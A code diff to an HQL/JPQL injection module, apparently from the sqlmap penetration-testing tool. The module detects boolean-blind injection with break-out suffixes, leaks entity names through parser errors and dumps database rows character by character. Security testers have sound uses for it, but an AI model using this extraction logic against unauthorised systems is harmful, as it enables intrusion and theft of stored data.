@@ -1,29 +1,37 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
 import re
-import time
 
 from collections import namedtuple
 
 from lib.core.common import beep
 from lib.core.common import randomStr
+from lib.core.common import urldecode
 from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import logger
 from lib.core.enums import CUSTOM_LOGGING
 from lib.core.enums import PLACE
-from lib.utils.nonsql import InconclusiveError
-from lib.utils.nonsql import INCONCLUSIVE_MARK
-from lib.utils.nonsql import userDecision
-from lib.utils.nonsql import resolveBit
-from lib.utils.nonsql import sqlErrorPresent
 from lib.utils.nonsql import blockedStatus
+from lib.utils.nonsql import customPostOriginalValue
+from lib.utils.nonsql import customPostPayload
+from lib.utils.nonsql import evaluated
+from lib.utils.nonsql import INCONCLUSIVE_MARK
+from lib.utils.nonsql import InconclusiveError
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFinding
+from lib.utils.nonsql import reportRecords
+from lib.utils.nonsql import resolveBit
+from lib.utils.nonsql import skipParameter
+from lib.utils.nonsql import sqlErrorPresent
+from lib.utils.nonsql import stripReflection
+from lib.utils.nonsql import twinOperands
+from lib.utils.nonsql import userDecision
 from lib.utils.nonsql import userOracleActive
 from lib.core.settings import HQL_CHAR_MAX
 from lib.core.settings import HQL_CHAR_MIN
@@ -37,7 +45,7 @@ from lib.core.settings import HQL_MAX_RECORDS
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
 from lib.utils.xrange import xrange
-from thirdparty.six.moves.urllib.parse import quote as _quote
+from lib.utils.nonsql import quote as _quote
 
 
 SENTINEL = randomStr(length=10, lowercase=True)
@@ -79,7 +87,7 @@ Slot.__new__.__defaults__ = (None,) * 7
 
 
 def _delim(place):
-    return (conf.cookieDel or ';') if place == PLACE.COOKIE else '&'
+    return (conf.cookieDel or ';') if place == PLACE.COOKIE else (conf.paramDel or '&')
 
 
 def _confParameters(place):
@@ -90,10 +98,12 @@ def _confParameters(place):
 
 
 def _originalValue(place, parameter):
+    if place == PLACE.CUSTOM_POST:
+        return customPostOriginalValue(place, parameter)
     for segment in _confParameters(place).split(_delim(place)):
         name, _, value = segment.partition('=')
         if name.strip() == parameter:
-            return value
+            return urldecode(value, convall=True)       # Note: encoded (back) in _send()
     return conf.paramDict.get(place, {}).get(parameter) or ""
 
 
@@ -118,32 +128,41 @@ def _replaceSegment(place, parameter, value):
     return delimiter.join(retVal)
 
 
-def _send(place, parameter, value):
+def _send(place, parameter, value, errorBody=False):
     """Issue a single HTTP request with the target parameter set to `value`,
     temporarily mutating conf.parameters so sqlmap's normal request machinery
-    (URL construction, cookies, headers, encodings) is fully preserved."""
-
-    if conf.delay:
-        time.sleep(conf.delay)
+    (URL construction, cookies, headers, encodings) is fully preserved.
+    `errorBody` keeps a 5xx response body for parser-diagnostic probes while still
+    rejecting it as a boolean-oracle sample."""
 
     old_params = conf.parameters.get(place, "")
-    # Note: URL encoded value (raw '+', '&', '%', '#', '?' would be misinterpreted), as with other non-SQL engines (e.g. OData)
-    conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
+    kwargs = {}
+    if place == PLACE.CUSTOM_POST:
+        payload = customPostPayload(place, parameter, value)
+        if payload is None:
+            return None
+        kwargs["post"] = payload
+    else:
+        # Note: URL encoded value (raw '+', '&', '%', '#', '?' would be misinterpreted), as with other non-SQL engines (e.g. OData)
+        conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
 
     try:
         if conf.verbose >= 3:
             logger.log(CUSTOM_LOGGING.PAYLOAD, "%s=%s" % (parameter, value))
-        page, _, code = Request.getPage(raise404=False, silent=True)
+        page, _, code = Request.getPage(raise404=False, silent=True, **kwargs)
         # a transport failure or a BLOCKED/ERROR status (5xx, 403/429) is not a usable oracle sample -
-        # signal None so the boolean routines (which reject None) can never decide a bit on it
-        if blockedStatus(code):
+        # signal None so the boolean routines (which reject None) can never decide a bit on it. Error
+        # probes opt into keeping a 5xx body because Hibernate/JPQL parser diagnostics commonly arrive
+        # with HTTP 500.
+        if blockedStatus(code) and not (errorBody and code >= 500):
             return None
-        return page or ""
+        return stripReflection(page, value) or ""
     except Exception as ex:
         logger.debug("HQL probe request failed: %s" % getUnicode(ex))
         return None
     finally:
-        conf.parameters[place] = old_params
+        if place != PLACE.CUSTOM_POST:
+            conf.parameters[place] = old_params
 
 
 def _isError(page):
@@ -175,11 +194,13 @@ def _probeError(place, parameter):
     Returns (backend, page) - a hint only; the boolean oracle is authoritative."""
 
     original = _originalValue(place, parameter) or "1"
-    normal = _send(place, parameter, original)
+    normal = _send(place, parameter, original, errorBody=True)
+    if normal is None:
+        return None, None
 
     for suffix in ("'", '"', "'||", " and", ")"):
-        broken = _send(place, parameter, original + suffix)
-        if not broken or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
+        broken = _send(place, parameter, original + suffix, errorBody=True)
+        if broken is None or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
             continue
         backend = _backendFromError(broken)
         if backend and not _isError(normal):
@@ -195,13 +216,15 @@ def _boolean(truthy, falsy):
     truePage = truthy()
     if truePage is None or _isError(truePage):
         return None
-    if _ratio(truePage, truthy()) < UPPER_RATIO_BOUND:
+    truePage2 = truthy()
+    if truePage2 is None or _isError(truePage2) or _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
         return None
 
     falsePage = falsy()
     if falsePage is None or _isError(falsePage):
         return None
-    if _ratio(falsePage, falsy()) < UPPER_RATIO_BOUND:
+    falsePage2 = falsy()
+    if falsePage2 is None or _isError(falsePage2) or _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
         return None
 
     # honor an explicit user oracle (--string/--not-string/--regexp) over raw similarity
@@ -214,6 +237,16 @@ def _boolean(truthy, falsy):
     return None
 
 
+def _evaluated(place, parameter, template, falsePayload, wrap):
+    """Requires that a further (textually different) comparison acts the same"""
+
+    def twin():
+        first, second = twinOperands()
+        return _send(place, parameter, wrap("%s>%s" % (first, second))), _send(place, parameter, wrap("%s>%s" % (second, first)))
+
+    return evaluated(template, _send(place, parameter, falsePayload) or "", twin, _isError)
+
+
 def _detectBoolean(place, parameter):
     """Return (template, payload, boundary) for boolean-blind HQL injection."""
 
@@ -224,8 +257,9 @@ def _detectBoolean(place, parameter):
         falsePayload = original + false_bk
         template = _boolean(lambda p=truePayload: _send(place, parameter, p),
                             lambda p=falsePayload: _send(place, parameter, p))
-        if template:
-            return template, truePayload, Boundary(prefix, suffix, sentinel)
+        boundary = Boundary(prefix, suffix, sentinel)
+        if template is not None and _evaluated(place, parameter, template, falsePayload, lambda _: _wrap(_base(boundary, original), boundary, _)):
+            return template, truePayload, boundary
 
     return None, None, None
 
@@ -270,7 +304,7 @@ def _confirmHql(place, parameter, boundary, original):
     base = _base(boundary, original)
     for truePred, falsePred in _HQL_PREDICATES:
         if _boolean(lambda p=_wrap(base, boundary, truePred): _send(place, parameter, p),
-                    lambda p=_wrap(base, boundary, falsePred): _send(place, parameter, p)):
+                    lambda p=_wrap(base, boundary, falsePred): _send(place, parameter, p)) is not None:
             return True
     return False
 
@@ -302,9 +336,11 @@ def _makeOracle(place, parameter, boundary, original):
 
     if trueTemplate is None or falseTemplate is None or _isError(trueTemplate) or _isError(falseTemplate):
         return None
-    if _ratio(trueTemplate, _send(place, parameter, truePayload)) < UPPER_RATIO_BOUND:      # reproduce true
+    trueAgain = _send(place, parameter, truePayload)
+    if trueAgain is None or _isError(trueAgain) or _ratio(trueTemplate, trueAgain) < UPPER_RATIO_BOUND:      # reproduce true
         return None
-    if _ratio(falseTemplate, _send(place, parameter, falsePayload)) < UPPER_RATIO_BOUND:    # reproduce false
+    falseAgain = _send(place, parameter, falsePayload)
+    if falseAgain is None or _isError(falseAgain) or _ratio(falseTemplate, falseAgain) < UPPER_RATIO_BOUND:    # reproduce false
         return None
     if _ratio(trueTemplate, falseTemplate) >= UPPER_RATIO_BOUND:      # not separable -> can't extract
         return None
@@ -337,7 +373,7 @@ def _leakEntity(place, parameter, boundary, original):
 
     for reference in ("%s", "u.%s", "e.%s", "o.%s", "x.%s", "this.%s"):
         predicate = "%s IS NOT NULL" % (reference % marker)
-        page = _send(place, parameter, _wrap(base, boundary, predicate))
+        page = _send(place, parameter, _wrap(base, boundary, predicate), errorBody=True)
         entity = _entityFromError(page)
         if entity:
             return entity
@@ -461,30 +497,10 @@ def _inferValue(truth, entity, attribute, pin, after=None, maxLen=HQL_MAX_LENGTH
             chars.append(_CS_LITERAL[lo - 1])
     except InconclusiveError:
         # abort this value rather than emit a length/char chosen from an ambiguous bit
-        logger.warning("HQL extraction aborted for '%s.%s' (oracle inconclusive after retries)" % (entity, attribute))
+        logger.warning("HQL extraction aborted for '%s.%s' (responses still inconclusive after retries)" % (entity, attribute))
         return None
 
     return "".join(chars)
-
-
-def _grid(columns, rows):
-    columns = [getUnicode(_) for _ in columns]
-    rows = [[getUnicode(_) for _ in row] for row in rows]
-
-    widths = []
-    for index, column in enumerate(columns):
-        width = len(column)
-        for row in rows:
-            if index < len(row):
-                width = max(width, len(getUnicode(row[index])))
-        widths.append(width)
-
-    separator = "+-" + "-+-".join("-" * _ for _ in widths) + "-+"
-
-    def line(cells):
-        return "| " + " | ".join((getUnicode(cells[index]) if index < len(cells) else "").ljust(widths[index]) for index in xrange(len(columns))) + " |"
-
-    return "\n".join([separator, line(columns), separator] + [line(row) for row in rows] + [separator])
 
 
 def _dumpEntity(oracle, place, parameter, entity):
@@ -493,7 +509,7 @@ def _dumpEntity(oracle, place, parameter, entity):
     logger.info("enumerating mapped attributes of entity '%s'" % entity)
     fields = _enumFields(oracle, entity)
     if not fields:
-        logger.warning("entity '%s' confirmed but no common attribute resolved; the model may use non-standard names" % entity)
+        logger.warning("entity '%s' confirmed, but none of its attributes could be identified (it might use non-standard attribute names)" % entity)
         return
 
     pin = "id" if "id" in fields else fields[0]
@@ -511,7 +527,7 @@ def _dumpEntity(oracle, place, parameter, entity):
             # None => the NEXT-row pin was INCONCLUSIVE (oracle aborted), NOT "no more rows". Stop, but
             # flag the table PARTIAL rather than silently presenting it as the complete set.
             partial = True
-            logger.warning("next-row pin for entity '%s' is inconclusive; the dumped table is PARTIAL" % entity)
+            logger.warning("could not determine the next row of entity '%s', so the dumped table is partial" % entity)
             break
         if not pinValue:                            # "" => genuine end (no further row)
             break
@@ -531,15 +547,15 @@ def _dumpEntity(oracle, place, parameter, entity):
             # the first row is recovered - flag the table PARTIAL rather than imply it is complete
             if len(rows) == 1:
                 partial = True
-                logger.warning("entity '%s' pin '%s' is non-numeric; only the first row is enumerable (table is PARTIAL)" % (entity, pin))
+                logger.warning("entity '%s' has non-numeric key attribute '%s', so only its first row can be retrieved (table is partial)" % (entity, pin))
             break
         after = pinValue
     else:
-        logger.warning("entity '%s' hit the HQL_MAX_RECORDS (%d) cap; some records may be omitted" % (entity, HQL_MAX_RECORDS))
+        logger.warning("entity '%s' reached the limit of %d records, some records might be omitted" % (entity, HQL_MAX_RECORDS))
         partial = True                              # a truncated cap is NOT a complete dump
 
-    completeness = ", PARTIAL - row enumeration aborted before the end" if partial else ""
-    conf.dumper.singleString("HQL: %s parameter '%s' entity '%s' (%d record%s%s, ordered by %s):\n%s" % (place, parameter, entity, len(rows), "s" if len(rows) != 1 else "", completeness, pin, _grid(columns, rows)))
+    completeness = ", partial due to aborted row enumeration" if partial else ""
+    reportRecords("HQL: %s parameter '%s' entity '%s' (%d record%s%s, ordered by %s)" % (place, parameter, entity, len(rows), "s" if len(rows) != 1 else "", completeness, pin), entity, columns, rows, completeness.strip(", ") or None)
 
 
 def hqlScan():
@@ -552,15 +568,15 @@ def hqlScan():
     logger.debug(debugMsg)
 
     if not conf.paramDict:
-        logger.error("no request parameters to test (use --data, GET params, or similar)")
+        logger.error("no parameter(s) found for testing (e.g. provide GET parameters or option '--data')")
         return
 
-    tested = 0
+    tested = found = 0
     slots = []
 
     for place in (_ for _ in HQL_PLACES if _ in conf.paramDict):
         for parameter in list(conf.paramDict[place].keys()):
-            if conf.testParameter and parameter not in conf.testParameter:
+            if skipParameter(place, parameter):
                 continue
 
             tested += 1
@@ -571,9 +587,9 @@ def hqlScan():
                 logger.info("%s parameter '%s' reaches an ORM query parser (back-end: '%s')" % (place, parameter, backendHint))
 
             template, payload, boundary = _detectBoolean(place, parameter)
-            if not template:
+            if template is None:
                 if backendHint:
-                    logger.info("%s parameter '%s' errors in the ORM parser but no boolean oracle was established" % (place, parameter))
+                    logger.info("%s parameter '%s' triggers ORM parser errors, but no boolean-based blind injection could be established" % (place, parameter))
                 continue
 
             # CRITICAL: HQL compiles TO SQL, so a bare boolean break-out (`' or '1'='1`) is IDENTICAL
@@ -586,14 +602,15 @@ def hqlScan():
             if not backendHint:
                 if _confirmHql(place, parameter, boundary, original):
                     backendHint = "Hibernate (HQL/JPQL)"
-                    logger.info("%s parameter '%s' confirmed HQL/JPQL via ORM-only constructs (no error leakage needed)" % (place, parameter))
+                    logger.info("HQL/JPQL injection confirmed for %s parameter '%s'" % (place, parameter))
                 else:
-                    logger.info("%s parameter '%s' yields a boolean oracle but shows no ORM/Hibernate evidence - indistinguishable from classic SQL injection; not reporting as HQL (re-run without '--hql' to test for SQLi)" % (place, parameter))
+                    logger.info("%s parameter '%s' appears to be injectable, but not specifically through HQL (probably SQL injection). Rerun without switch '--hql'" % (place, parameter))
                     continue
 
             backend = backendHint
             # Error leakage only helps when the app actually reflects diagnostics
             entity = _leakEntity(place, parameter, boundary, original) if backendHint else None
+            found += 1
             if conf.beep:
                 beep()
 
@@ -601,23 +618,26 @@ def hqlScan():
             if oracle is None:
                 # confirmed HQL, but the extraction true/false models are not reliably separable ->
                 # report the finding WITHOUT dumping (never fabricate entity/field data)
-                logger.info("%s parameter '%s' is vulnerable to HQL injection (back-end: '%s'%s); "
-                            "extraction disabled (true/false models not reliably separable)" % (place, parameter, backend, ", entity: '%s'" % entity if entity else ""))
-                conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: HQL injection\n    Title: HQL boolean-based blind (extraction unavailable)\n    Payload: %s=%s\n---" % (parameter, place, parameter, payload))
+                logger.info("%s parameter '%s' is vulnerable to HQL injection (back-end: '%s'%s), but "
+                            "data extraction is disabled (true and false responses are not reliably distinguishable)" % (place, parameter, backend, ", entity: '%s'" % entity if entity else ""))
+                reportFinding(parameter, place, "HQL injection", "HQL boolean-based blind (extraction unavailable)", payload, backend)
                 continue
             logger.info("%s parameter '%s' is vulnerable to HQL injection (back-end: '%s'%s)" % (place, parameter, backend, ", entity: '%s'" % entity if entity else ""))
             slots.append(Slot(place=place, parameter=parameter, backend=backend,
                               entity=entity, oracle=oracle, boundary=boundary, payload=payload))
 
     if not slots:
-        if tested:
+        if found:
+            logger.info("HQL injection confirmed, but data cannot be extracted through it")
+            logger.info("HQL scan complete")
+        elif tested:
             logger.warning("no parameter appears to be injectable via HQL injection (%d tested)" % tested)
         else:
             logger.warning("no parameters found to test for HQL injection")
         return
 
     for slot in slots:
-        conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: HQL injection\n    Title: HQL boolean-based blind\n    Payload: %s=%s\n---" % (slot.parameter, slot.place, slot.parameter, slot.payload))
+        reportFinding(slot.parameter, slot.place, "HQL injection", "HQL boolean-based blind", slot.payload, slot.backend)
 
     # Blind extraction covers as much of the mapped model as reachable: the error-leaked
     # entity (if any) plus every common entity the boolean oracle confirms is mapped.
@@ -628,13 +648,13 @@ def hqlScan():
     if leaked:
         entities.append(leaked)
 
-    logger.info("recovering mapped entities through the boolean oracle")
+    logger.info("recovering mapped entities through boolean-based blind injection")
     for entity in _bruteEntities(slot.oracle):
         if entity not in entities:
             entities.append(entity)
 
     if not entities:
-        logger.info("HQL injection confirmed; could not resolve a mapped entity for blind extraction")
+        logger.info("HQL injection confirmed, but no mapped entity could be identified for data extraction")
         logger.info("HQL scan complete")
         return
 
